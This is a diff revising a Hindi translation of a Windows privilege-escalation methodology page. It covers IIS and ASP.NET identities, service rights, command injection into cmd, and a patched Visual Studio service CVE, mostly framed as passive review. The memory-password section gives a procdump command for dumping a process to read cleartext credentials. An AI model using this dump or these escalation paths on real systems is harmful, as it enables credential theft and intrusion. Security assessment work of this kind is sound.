+ASP.NET डायनेमिक कंपाइलेशन समीक्षा के लिए एक अलग पथ प्रस्तुत करता है: एप्लिकेशन की कंपाइलेशन निर्देशिका में बनाई गई फ़ाइलें। डिफ़ॉल्ट रूप से, संबंधित .NET Framework इंस्टॉलेशन के नीचे `Temporary ASP.NET Files` निर्देशिका होती है, लेकिन एप्लिकेशन का `<compilation tempDirectory>` इसे बदल सकता है। [Microsoft इस स्थान और प्रति-एप्लिकेशन उपनिर्देशिकाओं का दस्तावेज़ देता है](https://learn.microsoft.com/en-us/previous-versions/aspnet/ms366723%28v%3Dvs.100%29) और [सुझाव देता है कि जब एप्लिकेशन पूल एक-दूसरे पर भरोसा न करते हों, तो कंपाइलेशन निर्देशिकाओं को अलग रखा जाए](https://learn.microsoft.com/en-us/iis/manage/creating-websites/provisioning-iis-7-sites-for-shared-hosting#configuring-aspnet-temporary-compilation-directories)। यदि कम विशेषाधिकार वाला टोकन **विशिष्ट** एप्लिकेशन के कैश में जनरेट किए गए स्रोत को बदल सकता है, तो निर्धारित करें कि क्या वह एप्लिकेशन उसे अधिक विशेषाधिकार वाली [वर्कर-प्रोसेस पहचान](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities) के अंतर्गत फिर से कंपाइल करता है। केवल किसी फ़ाइल या डायरेक्टरी का ACL कोड निष्पादन सिद्ध नहीं करता: कैश का मिलान सक्रिय एप्लिकेशन, प्रभावी टोकन और ACL, कंपाइलेशन सेटिंग, प्रोसेस पहचान और किसी भी री-कंपाइलेशन के समय से करें। केवल-पठन मेटाडेटा समीक्षा का उपयोग करें; गणना के दौरान कंपाइलेशन ट्रिगर न करें और न ही कैश फ़ाइलें बदलें।
 
-`ApplicationPoolIdentity` या `NetworkService` के रूप में configured IIS pool अक्सर domain resources के साथ **host computer account** के रूप में authenticate करता है, भले ही उसका local token low-privileged हो। `LocalSystem` को local स्तर पर पहले से ही उच्च privileges प्राप्त होते हैं और यह network पर computer account का भी उपयोग करता है; `LocalService` आम तौर पर anonymous network credentials प्रस्तुत करता है। `SpecificUser` pool इसके बजाय अपना configured account उपयोग करता है। [Microsoft इन identity types का दस्तावेज़ देता है](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/applicationpools/add/processmodel) और [application-pool network identity का भी](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities)। छोड़ी गई identity setting pool defaults inherit कर सकती है, जो IIS generations के अनुसार अलग होते हैं, इसलिए pool name के आधार पर अनुमान लगाने के बजाय effective configuration पता करें। यदि code execution ऐसे pool तक पहुँचता है जिसकी network identity computer account है, तो उस **विशिष्ट computer** के directory rights जाँचें। [DCSync](../active-directory-methodology/dcsync.md) के लिए domain naming context पर replication rights आवश्यक हैं; केवल machine-account ticket या host role से ये rights साबित नहीं होते। Passive enumeration में configuration और ACLs की जाँच करें; file upload न करें, network authentication न करें और tickets request न करें।
+`ApplicationPoolIdentity` या `NetworkService` के रूप में कॉन्फ़िगर किया गया IIS पूल आमतौर पर डोमेन संसाधनों के साथ **होस्ट कंप्यूटर खाते** के रूप में प्रमाणीकरण करता है, भले ही उसका स्थानीय टोकन कम विशेषाधिकार वाला हो। `LocalSystem` को स्थानीय स्तर पर पहले से ही उच्च विशेषाधिकार प्राप्त हैं और यह नेटवर्क पर कंप्यूटर खाते का भी उपयोग करता है; `LocalService` आम तौर पर अनाम नेटवर्क क्रेडेंशियल प्रस्तुत करता है। इसके बजाय, `SpecificUser` पूल अपने कॉन्फ़िगर किए गए खाते का उपयोग करता है। [Microsoft इन पहचान प्रकारों का दस्तावेज़ीकरण करता है](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/applicationpools/add/processmodel) और [एप्लिकेशन-पूल की नेटवर्क पहचान](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities) का भी। छोड़ी गई पहचान सेटिंग में पूल के डिफ़ॉल्ट मान विरासत में मिल सकते हैं, जो IIS के अलग-अलग संस्करणों में भिन्न होते हैं; इसलिए पूल के नाम से अनुमान लगाने के बजाय प्रभावी कॉन्फ़िगरेशन निर्धारित करें। यदि कोड निष्पादन कंप्यूटर-खाता नेटवर्क पहचान वाले पूल तक पहुँचता है, तो उस **विशिष्ट कंप्यूटर** के डायरेक्टरी अधिकारों का आकलन करें। [DCSync](../active-directory-methodology/dcsync.md) के लिए डोमेन नामकरण संदर्भ पर प्रतिकृति अधिकार आवश्यक हैं; केवल मशीन-खाता टिकट या होस्ट की भूमिका से ये अधिकार सिद्ध नहीं होते। निष्क्रिय गणना में फ़ाइल अपलोड किए बिना, नेटवर्क प्रमाणीकरण किए बिना या टिकट माँगे बिना कॉन्फ़िगरेशन और ACL की जाँच करनी चाहिए।
 
-ऐसे readable ASP.NET handler के लिए जो helper process शुरू करता है, request से प्राप्त किसी भी value को authentication, decryption, validation और command construction के दौरान trace करें। यदि कोई handler decoded token को `ProcessStartInfo("cmd", "/c ...")` में जोड़ता है, तो shell metacharacters के कारण command बदल सकती है; [Microsoft `cmd` के special characters का दस्तावेज़ देता है](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cmd)। पुष्टि करें कि untrusted caller decoded value को वास्तव में प्रभावित कर सकता है और handler तक पहुँच सकता है, फिर effective application-pool या impersonated identity और child process की identity पता करें। Readable source line, localhost listener या token-format की कमजोरी मात्र से privileged command execution साबित नहीं होता। Passive enumeration के दौरान forged requests भेजे बिना या helper चलाए बिना source और pool configuration की समीक्षा करें।
+ऐसे पढ़ने योग्य ASP.NET हैंडलर के लिए, जो सहायक प्रक्रिया शुरू करता है, अनुरोध से प्राप्त किसी भी मान को प्रमाणीकरण, डिक्रिप्शन, सत्यापन और कमांड निर्माण के दौरान ट्रेस करें। जो हैंडलर डिकोड किए गए टोकन को `ProcessStartInfo("cmd", "/c ...")` में जोड़ता है, वह शेल मेटाकैरेक्टरों को कमांड बदलने की अनुमति दे सकता है; [Microsoft, `cmd` के विशेष वर्णों का दस्तावेज़ीकरण करता है](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cmd)। पुष्टि करें कि कोई अविश्वसनीय कॉलर वास्तव में डिकोड किए गए मान को प्रभावित कर सकता है और हैंडलर तक पहुँच सकता है; फिर प्रभावी एप्लिकेशन-पूल या प्रतिरूपित पहचान और चाइल्ड प्रोसेस की पहचान निर्धारित करें। पढ़ने योग्य स्रोत-पंक्ति, लोकलहोस्ट लिसनर या टोकन-फ़ॉर्मैट की कमजोरी—इनमें से कोई भी अकेले विशेषाधिकार प्राप्त कमांड निष्पादन सिद्ध नहीं करता। निष्क्रिय गणना के दौरान जाली अनुरोध भेजे बिना या सहायक प्रोग्राम चलाए बिना स्रोत और पूल कॉन्फ़िगरेशन की समीक्षा करें।
 
-Windows पर PHP service के लिए, request-controlled path को [`include` या `require`](https://www.php.net/manual/en/function.include.php) में देने से lower-user-writable PHP file worker की identity के अंतर्गत evaluate हो सकती है। पुष्टि करें कि request उस statement तक पहुँच सकती है, resolved path ऐसी file को इंगित करता है जिसे lower user modify कर सकता है और worker read कर सकता है, लागू PHP path restrictions include की अनुमति देती हैं, और worker वास्तव में higher privileges के साथ चलता है। Loopback listener या writable file मात्र से यह chain साबित नहीं होती; passive enumeration के दौरान endpoint invoke किए बिना source, service identity और file ACLs जाँचें।
+Windows पर PHP सेवा के लिए, अनुरोध द्वारा नियंत्रित पथ जिसे [`include` या `require`](https://www.php.net/manual/en/function.include.php) को दिया जाता है, कम विशेषाधिकार वाले उपयोगकर्ता द्वारा लिखी जा सकने वाली PHP फ़ाइल का मूल्यांकन वर्कर की पहचान के अंतर्गत कर सकता है। पुष्टि करें कि अनुरोध उस कथन तक पहुँच सकता है, हल किया गया पथ ऐसी फ़ाइल को इंगित करता है जिसे कम विशेषाधिकार वाला उपयोगकर्ता संशोधित कर सकता है और वर्कर पढ़ सकता है, लागू PHP पथ प्रतिबंध include की अनुमति देते हैं, और वर्कर वास्तव में उच्च विशेषाधिकारों के साथ चलता है। केवल लूपबैक लिसनर या लिखी जा सकने वाली फ़ाइल इस श्रृंखला को स्थापित नहीं करती; निष्क्रिय गणना के दौरान एंडपॉइंट को कॉल किए बिना स्रोत, सेवा पहचान और फ़ाइल ACL की जाँच करें।
 
-### Memory Password mining
+### <span class="translation-source-anchor" id="memory-password-mining"></span>मेमोरी से पासवर्ड निकालना
 
-Sysinternals के **procdump** का उपयोग करके running process का memory dump बनाया जा सकता है। FTP जैसी services में **credentials memory में clear text में होते हैं**; memory dump करके credentials पढ़ने की कोशिश करें।
+आप Sysinternals के **procdump** का उपयोग करके चल रही प्रक्रिया का मेमोरी डंप बना सकते हैं। FTP जैसी सेवाओं के **क्रेडेंशियल मेमोरी में स्पष्ट-पाठ में होते हैं**; मेमोरी डंप करके क्रेडेंशियल पढ़ने का प्रयास करें।
 
 ```bash
 procdump.exe -accepteula -ma <proc_name_tasklist>
 ```
 
-### असुरक्षित GUI ऐप्स
+### <span class="translation-source-anchor" id="insecure-gui-apps"></span>असुरक्षित GUI ऐप्स
 
-**SYSTEM के रूप में चलने वाले ऐप्लिकेशन किसी उपयोगकर्ता को CMD खोलने या डायरेक्टरी ब्राउज़ करने दे सकते हैं।**
+**SYSTEM के रूप में चलने वाले एप्लिकेशन किसी उपयोगकर्ता को CMD शुरू करने या डायरेक्टरी ब्राउज़ करने की अनुमति दे सकते हैं।**
 
-उदाहरण: "Windows Help and Support" (Windows + F1), "command prompt" खोजें, फिर "Click to open Command Prompt" पर क्लिक करें।
+उदाहरण: "Windows Help and Support" (Windows + F1), "command prompt" खोजें, "Click to open Command Prompt" पर क्लिक करें
 
-### विशेषाधिकार-प्राप्त project-file import
+### <span class="translation-source-anchor" id="privileged-project-file-import"></span>विशेषाधिकार प्राप्त प्रोजेक्ट-फ़ाइल आयात
 
-जो ऐप्लिकेशन किसी कम-विशेषाधिकार वाले उपयोगकर्ता द्वारा लिखे जा सकने वाले drop directory से projects को अपने-आप खोलता है, वह importer के account के अंतर्गत input trust boundary पार करता है। **सटीक writable path**, उसे खोलने वाली process या task, उसकी प्रभावी पहचान और parser build की समीक्षा करें। [Ghidra project खोलने/restore करने से जुड़ी ऐतिहासिक समस्या](https://github.com/NationalSecurityAgency/ghidra/issues/71) में project metadata के XML external entities की अनुमति थी; Windows पर network entity, importing account से authentication करा सकती थी, यदि [outbound SMB और NTLM policy](https://learn.microsoft.com/en-us/windows-server/storage/file-server/smb-ntlm-blocking) इसकी अनुमति देती हो। यह credential-exposure का संकेत है, तुरंत administrator access नहीं: response का उपयोग किसी अलग अधिकृत या vulnerable path से संभव होना चाहिए, और मौजूदा builds का आकलन उनकी वास्तविक patch स्थिति के आधार पर होना चाहिए। Passive enumeration के दौरान crafted project न खोलें; import workflow और ACLs की जाँच करें।
+ऐसा एप्लिकेशन जो कम-विशेषाधिकार वाले उपयोगकर्ता द्वारा लिखी जा सकने वाली ड्रॉप डायरेक्टरी से प्रोजेक्ट अपने-आप खोलता है, आयातकर्ता के खाते के अंतर्गत इनपुट ट्रस्ट सीमा पार करता है। **सटीक लिखने योग्य पथ**, उसे खोलने वाली प्रक्रिया या टास्क, उसकी प्रभावी पहचान और पार्सर बिल्ड की समीक्षा करें। एक [ऐतिहासिक Ghidra प्रोजेक्ट खोलने/पुनर्स्थापित करने की समस्या](https://github.com/NationalSecurityAgency/ghidra/issues/71) के कारण प्रोजेक्ट मेटाडेटा में XML बाहरी इकाइयाँ स्वीकार की जा सकती थीं; यदि [आउटबाउंड SMB और NTLM नीति](https://learn.microsoft.com/en-us/windows-server/storage/file-server/smb-ntlm-blocking) इसकी अनुमति देती है, तो Windows पर नेटवर्क इकाई आयातकर्ता खाते से प्रमाणीकरण करवा सकती थी। यह क्रेडेंशियल उजागर होने की संभावना का संकेत है, न कि तत्काल प्रशासक पहुँच का: प्रतिक्रिया को किसी अलग अधिकृत या असुरक्षित पथ के ज़रिए उपयोग किया जा सकना चाहिए, और मौजूदा बिल्ड का आकलन उनकी वास्तविक पैच स्थिति के आधार पर किया जाना चाहिए। निष्क्रिय गणना के दौरान कोई विशेष रूप से तैयार किया गया प्रोजेक्ट न खोलें; आयात कार्यप्रवाह और ACL की जाँच करें।
 
-## Services
+## <span class="translation-source-anchor" id="services"></span>सर्विस
 
-Service Control Manager (SCM) object का [`SC_MANAGER_CREATE_SERVICE` right](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights), किसी मौजूदा service के rights से अलग है। उस right के लिए सफल read-only [`OpenSCManager` access request](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-openscmanagerw) समीक्षा का संकेत है, इस बात का प्रमाण नहीं कि नई service चल सकती है। [`CreateService` एक handle लौटाता है](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicew), जिसमें creation के समय अनुरोधित service access होता है; बाद में service को फिर से खोलने पर अलग access check होता है और वह विफल हो सकता है, भले ही मूल handle इस्तेमाल किया जा सकता हो। प्रभावी local या remote token, granted handle rights, service account, start policy और executable path की अलग-अलग पुष्टि करें। Passive enumeration के दौरान service न बनाएँ और न शुरू करें।
+Service Control Manager (SCM) ऑब्जेक्ट का [`SC_MANAGER_CREATE_SERVICE` अधिकार](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights), किसी मौजूदा सेवा के अधिकारों से अलग होता है। उस अधिकार के लिए केवल-पढ़ने वाले [`OpenSCManager` पहुँच अनुरोध](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-openscmanagerw) का सफल होना समीक्षा के लिए एक संकेत है, इस बात का प्रमाण नहीं कि नई सेवा चल सकती है। [`CreateService` एक हैंडल लौटाता है](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicew), जिसमें निर्माण के समय माँगी गई सेवा पहुँच होती है; बाद में सेवा को फिर से खोलने पर अलग पहुँच जाँच होती है और यह विफल हो सकती है, भले ही मूल हैंडल का उपयोग किया जा सकता हो। प्रभावी स्थानीय या दूरस्थ टोकन, दिए गए हैंडल अधिकार, सेवा खाता, स्टार्ट नीति और निष्पादन योग्य फ़ाइल का पथ अलग-अलग सत्यापित करें। निष्क्रिय गणना के दौरान सेवा न बनाएँ और न शुरू करें।
 
-Remote service-install path के लिए, उन SCM rights का मिलान target पर उस share से करें जिस पर **वही network logon** लिख सकता हो, उसके underlying NTFS ACL और उस local executable path से जिसे service account चला सकता हो। यदि असामान्य रूप से व्यापक SCM rights और file-placement path, दोनों मौजूद हों, तो non-admin account यह सीमा पार कर सकता है; administrative share अनिवार्य शर्त नहीं है। केवल share write access या केवल SCM create-service का संकेत यह साबित नहीं करता कि नई service उच्चतर पहचान के अंतर्गत शुरू हो सकती है।
+दूरस्थ सेवा-स्थापना पथ के लिए, उन SCM अधिकारों का लक्ष्य पर ऐसे शेयर से मिलान करें जिस पर **उसी नेटवर्क लॉगऑन** को लिखने की अनुमति हो, उसके अंतर्निहित NTFS ACL से, और उस स्थानीय निष्पादन योग्य फ़ाइल के पथ से जिसे सेवा खाता चला सकता हो। यदि असामान्य रूप से व्यापक SCM अधिकार और फ़ाइल रखने का पथ—दोनों मौजूद हों, तो गैर-प्रशासक खाता यह सीमा पार कर सकता है; एडमिनिस्ट्रेटिव शेयर अनिवार्य शर्त नहीं है। केवल शेयर पर लिखने की पहुँच, या केवल SCM में सेवा बनाने का संकेत, यह साबित नहीं करता कि नई सेवा उच्चतर पहचान के अंतर्गत शुरू हो सकती है।
 
-कोई मौजूदा service startup, shutdown या किसी अन्य lifecycle event पर helper executable चला सकती है, भले ही वह helper उसके `ImagePath` में मौजूद न हो। यदि helper name किसी कम-विशेषाधिकार वाले उपयोगकर्ता द्वारा लिखी जा सकने वाली directory में resolve होता है और service उच्चतर पहचान के अंतर्गत चलती है, तो अनुपस्थित helper file को सशर्त replacement candidate माना जा सकता है। **वास्तविक service code या documented helper invocation**, resolved executable path और search order, directory में file बनाने के अधिकार, service identity और उपलब्ध lifecycle trigger की पुष्टि करें। केवल writable service directory या अनुपस्थित file से यह साबित नहीं होता कि service उस file को load करेगी; passive review के दौरान service शुरू या बंद न करें।
+कोई मौजूदा सेवा स्टार्टअप, शटडाउन या किसी अन्य जीवनचक्र घटना पर सहायक निष्पादन योग्य फ़ाइल चला सकती है, भले ही वह फ़ाइल उसके `ImagePath` में मौजूद न हो। यदि सहायक फ़ाइल का नाम किसी ऐसे डायरेक्टरी में खोजा जाता है जिस पर कम-विशेषाधिकार वाले उपयोगकर्ता को लिखने की अनुमति हो, और सेवा उच्चतर पहचान के अंतर्गत चलती हो, तो अनुपस्थित सहायक फ़ाइल को सशर्त रूप से प्रतिस्थापन के लिए इस्तेमाल किया जा सकता है। **वास्तविक सेवा कोड या दस्तावेज़ीकृत सहायक फ़ाइल चलाने की प्रक्रिया**, हल किया गया निष्पादन योग्य फ़ाइल पथ और खोज क्रम, डायरेक्टरी बनाने के अधिकार, सेवा की पहचान और उपलब्ध जीवनचक्र ट्रिगर की पुष्टि करें। सेवा डायरेक्टरी में लिखने की अनुमति होना या केवल किसी फ़ाइल का अनुपस्थित होना यह साबित नहीं करता कि सेवा उस फ़ाइल को लोड करेगी; निष्क्रिय समीक्षा के दौरान सेवा शुरू या बंद नहीं करनी चाहिए।
 
-किसी मौजूदा service के लिए, [`SERVICE_START` से `StartService` को arguments दिए जा सकते हैं](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-startservicew); यह [`SERVICE_CHANGE_CONFIG`](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights) से अलग है। Start access को केवल control right से अधिक मानने से पहले service के code या documented interface की समीक्षा करें। यदि यह caller द्वारा चुने गए argument को log या export path के रूप में इस्तेमाल करती है, तो service identity, argument से write तक के सटीक flow, path restrictions और **बनाई गई file** की permissions की पुष्टि करें। Protected directory में write करने से escalation तभी हो सकती है जब कोई अलग privileged consumer या loader उस file को स्वीकार करे; केवल writable log या start right पर्याप्त नहीं है। Passive inventory के दौरान service शुरू न करें और test file न बनाएँ।
+किसी मौजूदा सेवा के लिए, [`SERVICE_START` के माध्यम से `StartService` को आर्ग्युमेंट दिए जा सकते हैं](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-startservicew); यह [`SERVICE_CHANGE_CONFIG`](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights) से अलग है। सेवा के कोड या दस्तावेज़ीकृत इंटरफ़ेस की समीक्षा करें, इससे पहले कि स्टार्ट एक्सेस को केवल नियंत्रण-अधिकार से अधिक मानें। यदि यह कॉलर द्वारा चुने गए आर्ग्युमेंट को लॉग या एक्सपोर्ट पथ के रूप में इस्तेमाल करती है, तो सेवा की पहचान, आर्ग्युमेंट से लिखने तक के सटीक प्रवाह, पथ प्रतिबंधों और **बनाई गई फ़ाइल** की अनुमतियों की पुष्टि करें। किसी संरक्षित डायरेक्टरी में लिखना तभी विशेषाधिकार-वृद्धि का कारण बन सकता है, जब कोई अलग विशेषाधिकार-प्राप्त उपभोक्ता या लोडर उस फ़ाइल को स्वीकार करे; केवल लिखने योग्य लॉग या स्टार्ट अधिकार पर्याप्त नहीं है। निष्क्रिय इन्वेंटरी के दौरान सेवा शुरू नहीं करनी चाहिए या परीक्षण फ़ाइल नहीं बनानी चाहिए।
 
-NSClient++ monitoring agent के लिए, पढ़ी जा सकने वाली `nsclient.ini` एक **configuration review का संकेत** है: इसमें web credentials हो सकते हैं, जबकि `boot.ini` configuration को किसी अन्य स्थान पर redirect कर सकती है। वास्तविक service account, WEB listener और access policy की जाँच करें, और देखें कि authenticated role settings या scripts बदल सकता है या नहीं। Privileged execution के लिए `CheckExternalScripts` (या कोई अन्य enabled execution path), command register या modify करने का प्रभावी अधिकार और ऐसा trigger भी आवश्यक है जो उसे service identity के अंतर्गत चलाए। केवल loopback तक सीमित listener भी local user के लिए पहुँच योग्य हो सकती है, लेकिन केवल file path, password या listener से ये अधिकार साबित नहीं होते। Passive enumeration के दौरान secrets दिखाए या web API invoke किए बिना metadata और permissions की समीक्षा करें। देखें [NSClient++ file layout](https://nsclient.org/docs/concepts/file-layout/), [web और script security guidance](https://nsclient.org/docs/setup/securing/) और [external-script configuration](https://nsclient.org/docs/reference/check/CheckExternalScripts/)।
+NSClient++ मॉनिटरिंग एजेंट के लिए, पढ़ी जा सकने वाली `nsclient.ini` फ़ाइल **कॉन्फ़िगरेशन समीक्षा का सुराग** है: इसमें वेब क्रेडेंशियल हो सकते हैं, जबकि `boot.ini` कॉन्फ़िगरेशन को किसी दूसरी जगह पर रीडायरेक्ट कर सकती है। वास्तविक सेवा खाते, WEB लिसनर और एक्सेस नीति की जाँच करें, और यह भी कि प्रमाणित भूमिका सेटिंग या स्क्रिप्ट बदल सकती है या नहीं। विशेषाधिकार-प्राप्त निष्पादन के लिए अतिरिक्त रूप से `CheckExternalScripts` (या कोई अन्य सक्षम निष्पादन पथ), कमांड पंजीकृत करने या संशोधित करने का प्रभावी अधिकार, और सेवा पहचान के अंतर्गत उसे चलाने वाला ट्रिगर आवश्यक है। केवल लूपबैक पर सुनने वाला लिसनर भी किसी स्थानीय उपयोगकर्ता के लिए पहुँच योग्य हो सकता है, लेकिन केवल फ़ाइल पथ, पासवर्ड या लिसनर से उन अधिकारों की पुष्टि नहीं होती। निष्क्रिय गणना के दौरान रहस्यों को दिखाए या वेब API को कॉल किए बिना मेटाडेटा और अनुमतियों की समीक्षा करें। [NSClient++ फ़ाइल लेआउट](https://nsclient.org/docs/concepts/file-layout/), [वेब और स्क्रिप्ट सुरक्षा मार्गदर्शन](https://nsclient.org/docs/setup/securing/), और [बाहरी स्क्रिप्ट कॉन्फ़िगरेशन](https://nsclient.org/docs/reference/check/CheckExternalScripts/) देखें।
 
-यदि किसी service का `ImagePath` `nssm.exe` है, तो service का वास्तविक run-as account और उसका `HKLM\SYSTEM\CurrentControlSet\Services\<name>\Parameters\Application` value देखें: [NSSM child application को वहाँ रखता है](https://git.nssm.cc/nssm/nssm/src/96e7f4484a3dc962482c240909fd52b0e0226a60/registry.h), जबकि `AppDirectory` उसका configured working directory है। Wrapper की permissions को ही पूरी service boundary मानने से पहले child executable और उसकी parent-directory ACLs जाँचें। उस child द्वारा expose किया गया local WCF या SOAP endpoint समीक्षा का अलग संकेत है: पुष्टि करें कि कम-विशेषाधिकार वाला user listener तक पहुँच सकता है, उस user का input सटीक operation द्वारा स्वीकार किया जाता है, और service child असुरक्षित operation को उच्चतर पहचान के अंतर्गत चलाता है। Service account, endpoint URL या writable path अकेले escalation साबित नहीं करते; passive enumeration के दौरान service operations invoke करने से बचें।
+जिस सेवा का `ImagePath` `nssm.exe` हो, उसके लिए सेवा का वास्तविक रन-ऐज़ खाता और उसका `HKLM\SYSTEM\CurrentControlSet\Services\<name>\Parameters\Application` मान जाँचें: [NSSM चाइल्ड एप्लिकेशन को वहाँ संग्रहीत करता है](https://git.nssm.cc/nssm/nssm/src/96e7f4484a3dc962482c240909fd52b0e0226a60/registry.h), जबकि `AppDirectory` उसकी कॉन्फ़िगर की गई कार्यशील डायरेक्टरी है। रैपर की अनुमतियों को सेवा की पूरी सुरक्षा-सीमा मानने से पहले चाइल्ड एक्ज़ीक्यूटेबल और उसकी पैरेंट-डायरेक्टरी के ACL जाँचें। उस चाइल्ड द्वारा उजागर किया गया स्थानीय WCF या SOAP एंडपॉइंट समीक्षा का एक अलग सुराग है: पुष्टि करें कि कम विशेषाधिकार वाला उपयोगकर्ता लिसनर तक पहुँच सकता है, सटीक ऑपरेशन उसका इनपुट स्वीकार करता है, और सेवा चाइल्ड उच्चतर पहचान के अंतर्गत असुरक्षित ऑपरेशन निष्पादित करता है। केवल सेवा खाता, एंडपॉइंट URL या लिखने योग्य पथ विशेषाधिकार-वृद्धि साबित नहीं करता; निष्क्रिय गणना के दौरान सेवा ऑपरेशन कॉल करने से बचें।
 
-Custom WCF operation के लिए, caller द्वारा नियंत्रित string को किसी भी PowerShell runspace तक trace करें। [`Pipeline.Commands.AddScript script text जोड़ता है](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.commandcollection.addscript), और [`Pipeline.Invoke` pipeline चलाता है](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.pipeline.invoke)। Windows transport credentials वाला [`netTcpBinding`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/wcf/transport-of-nettcpbinding) client को authenticate करता है, लेकिन उस **विशिष्ट** operation को call करने की authorization और runspace की प्रभावी पहचान अलग से जाँची जानी चाहिए। कम-विशेषाधिकार वाले caller के input से उच्चतर service identity के अंतर्गत `AddScript` तक पहुँचने वाला path code-execution boundary है; केवल listening port, authenticated client या किसी असंबंधित assembly में unused method इसका प्रमाण नहीं है। Enumeration के दौरान endpoint invoke किए बिना deployed service, contract, authorization और impersonation settings की static समीक्षा करें।
+कस्टम WCF ऑपरेशन के लिए, कॉलर-नियंत्रित स्ट्रिंग को किसी भी PowerShell रनस्पेस तक ट्रेस करें। [`Pipeline.Commands.AddScript`](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.commandcollection.addscript), और [`Pipeline.Invoke`](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.pipeline.invoke)। [`netTcpBinding`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/wcf/transport-of-nettcpbinding) क्लाइंट को प्रमाणित करता है, लेकिन उस **विशिष्ट** ऑपरेशन को कॉल करने की अनुमति और रनस्पेस की प्रभावी पहचान की अलग-अलग जाँच करनी चाहिए। कम विशेषाधिकार वाले कॉलर के इनपुट से उच्चतर सेवा पहचान के अंतर्गत `AddScript` तक पहुँचने वाला रास्ता कोड-निष्पादन की सुरक्षा-सीमा है; केवल सुनता हुआ पोर्ट, प्रमाणित क्लाइंट या किसी असंबंधित असेंबली में अप्रयुक्त मेथड इसका प्रमाण नहीं है। गणना के दौरान एंडपॉइंट को कॉल किए बिना तैनात सेवा, कॉन्ट्रैक्ट, प्राधिकरण और इम्पर्सोनेशन सेटिंग्स की स्थिर रूप से समीक्षा करें।
 
-Service Triggers, कुछ शर्तें पूरी होने पर Windows को service शुरू करने देते हैं (named pipe/RPC endpoint activity, ETW events, IP availability, device arrival, GPO refresh आदि)। SERVICE_START rights न होने पर भी, उनके triggers सक्रिय करके अक्सर privileged services शुरू की जा सकती हैं। Enumeration और activation की तकनीकें यहाँ देखें:
+सेवा ट्रिगर Windows को कुछ स्थितियाँ होने पर सेवा शुरू करने देते हैं (नामित पाइप/RPC एंडपॉइंट गतिविधि, ETW इवेंट, IP उपलब्धता, डिवाइस का जुड़ना, GPO रिफ़्रेश आदि)। SERVICE_START अधिकार न होने पर भी, अक्सर उनके ट्रिगर सक्रिय करके विशेषाधिकार-प्राप्त सेवाएँ शुरू की जा सकती हैं। गणना और सक्रियण की तकनीकें यहाँ देखें:
 
 -
 {{#ref}}
 service-triggers.md
 {{#endref}}
 
-### Visual Studio diagnostic collector service
+### <span class="translation-source-anchor" id="visual-studio-diagnostic-collector-service"></span>Visual Studio डायग्नोस्टिक कलेक्टर सेवा
 
-C/C++ tooling वाले Visual Studio installations में `VSStandardCollectorService150` शामिल हो सकती है; यह diagnostic service `LocalSystem` के रूप में चलने के लिए configured होती है। [CVE-2024-20656](https://www.mdsec.co.uk/2024/01/cve-2024-20656-local-privilege-escalation-in-vsstandardcollectorservice150-service/) में service DACL reset को redirect करने के लिए junction और object-manager-link race का इस्तेमाल किया गया था। प्रदर्शित escalation के लिए usable Visual Studio Setup WMI Provider MSI repair path और उसका `C:\ProgramData\Microsoft\VisualStudio\SetupWMI\MofCompiler.exe` target भी आवश्यक था। इस component को जनवरी 2024 में fix किया गया था।
+C/C++ टूलिंग वाले Visual Studio इंस्टॉलेशन में `VSStandardCollectorService150` शामिल हो सकता है, जो `LocalSystem` के रूप में चलने के लिए कॉन्फ़िगर की गई एक डायग्नोस्टिक सेवा है। [CVE-2024-20656](https://www.mdsec.co.uk/2024/01/cve-2024-20656-local-privilege-escalation-in-vsstandardcollectorservice150-service/) में सेवा के DACL रीसेट को रीडायरेक्ट करने के लिए जंक्शन और ऑब्जेक्ट-मैनेजर-लिंक रेस का इस्तेमाल किया गया था। दिखाए गए विशेषाधिकार-वृद्धि के लिए उपयोग योग्य Visual Studio Setup WMI Provider MSI रिपेयर पथ और उसका `C:\ProgramData\Microsoft\VisualStudio\SetupWMI\MofCompiler.exe` लक्ष्य भी आवश्यक था। इस घटक को जनवरी 2024 में ठीक किया गया।
 
-Passive triage के लिए, उस service का account और binary path देखें, जाँचें कि Setup WMI compiler path मौजूद है या नहीं, और installed component की patch स्थिति verify करें। केवल service entry, Visual Studio product version या compiler file से यह साबित नहीं होता कि host vulnerable है। जाँच के लिए service शुरू करना या repair चलाना आवश्यक नहीं है।
+निष्क्रिय प्रारंभिक जाँच के लिए, केवल उस सेवा का खाता और बाइनरी पथ देखें, जाँचें कि Setup WMI कंपाइलर पथ मौजूद है या नहीं, और इंस्टॉल किए गए घटक का पैच स्टेटस सत्यापित करें। केवल सेवा प्रविष्टि, Visual Studio उत्पाद संस्करण या कंपाइलर फ़ाइल से यह साबित नहीं होता कि होस्ट असुरक्षित है। निरीक्षण के लिए सेवा शुरू करने या रिपेयर चलाने की ज़रूरत नहीं है।
 
-Services की सूची प्राप्त करें:
+सेवाओं की सूची प्राप्त करें:
 
 ```bash
 net start
@@ -736,21 +737,21 @@ sc query
 Get-Service
 ```
 
-### अनुमतियाँ
+### <span class="translation-source-anchor" id="permissions"></span>अनुमतियाँ
 
-आप किसी **service** की जानकारी पाने के लिए **sc** का उपयोग कर सकते हैं.
+किसी सेवा की जानकारी प्राप्त करने के लिए **sc** का उपयोग कर सकते हैं
